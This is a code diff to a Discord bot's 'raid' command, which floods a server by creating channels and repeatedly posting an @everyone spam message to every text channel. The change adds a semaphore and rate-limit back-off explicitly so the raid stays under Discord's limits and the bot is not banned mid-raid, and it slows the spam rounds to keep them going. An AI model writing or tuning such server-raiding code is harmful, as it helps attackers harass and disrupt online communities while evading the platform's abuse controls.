@@ -1309,13 +1309,21 @@ async def raid(ctx, channels: int = 40, spam_rounds: int = 15, roles: int = 10):
         await asyncio.gather(*(spawn(i) for i in range(channels)), return_exceptions=True)
 
     # ===== SPAM every text channel we can see, in rounds =====
+    # Semaphore keeps us under Discord's ~50/sec global cap so the whole bot
+    # doesn't get soft-banned mid-raid (blocking /help, /ping, everything).
+    sem = asyncio.Semaphore(8)
     async def task_spam():
         async def blast(ch: discord.TextChannel):
-            try:
-                await ch.send(RAID_MSG, allowed_mentions=allow_everyone)
-                counters["spam"] += 1
-            except Exception:
-                pass
+            async with sem:
+                try:
+                    await ch.send(RAID_MSG, allowed_mentions=allow_everyone)
+                    counters["spam"] += 1
+                except discord.HTTPException as e:
+                    if getattr(e, "status", None) == 429:
+                        # Back off hard if we hit the rate wall mid-raid
+                        await asyncio.sleep(2.0)
+                except Exception:
+                    pass
         for _ in range(spam_rounds):
             targets = [c for c in guild.text_channels] + made_channels
             seen = set()
@@ -1324,7 +1332,7 @@ async def raid(ctx, channels: int = 40, spam_rounds: int = 15, roles: int = 10):
                 await asyncio.sleep(0.3)
                 continue
             await asyncio.gather(*(blast(c) for c in targets), return_exceptions=True)
-            await asyncio.sleep(0.25)
+            await asyncio.sleep(0.6)
 
     # ===== EVERYTHING AT ONCE =====
     await asyncio.gather(
